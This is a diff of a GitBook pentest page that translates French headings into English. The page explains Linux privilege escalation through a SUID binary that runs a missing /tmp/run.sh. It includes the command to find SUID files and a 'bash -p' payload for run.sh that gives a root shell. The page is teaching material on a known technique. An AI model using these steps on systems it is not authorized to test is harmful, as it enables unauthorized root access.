@@ -2,9 +2,9 @@
 icon: id-card
 ---
 
-# Binaire SUID (fichier introuvable) - Élévation de privilèges Linux
+# SUID Binary (Missing File) - Linux Privilege Escalation
 
-#### Surmontage des privilèges pour rechercher des fichiers avec des droits SUID :
+#### Privilege escalation check for files with SUID rights:
 
 ```bash
 find / -perm -4000 2>/dev/null
@@ -12,11 +12,11 @@ find / -perm -4000 2>/dev/null
 
 <figure><img src="../../.gitbook/assets/image (1775).png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution d'un binaire cherchant un fichier "run.sh" dans le répertoire /tmp sans route spécifique.
+Run a binary looking for a "run.sh" file in the /tmp directory without a specific route.
 
 <figure><img src="../../.gitbook/assets/image (1776).png" alt=""><figcaption></figcaption></figure>
 
-#### Création du fichier "run.sh" dans /tmp avec le contenu suivant pour obtenir un shell root :
+#### Create the "run.sh" file in /tmp with the following content to get a root shell:
 
 ```bash
 bash -p
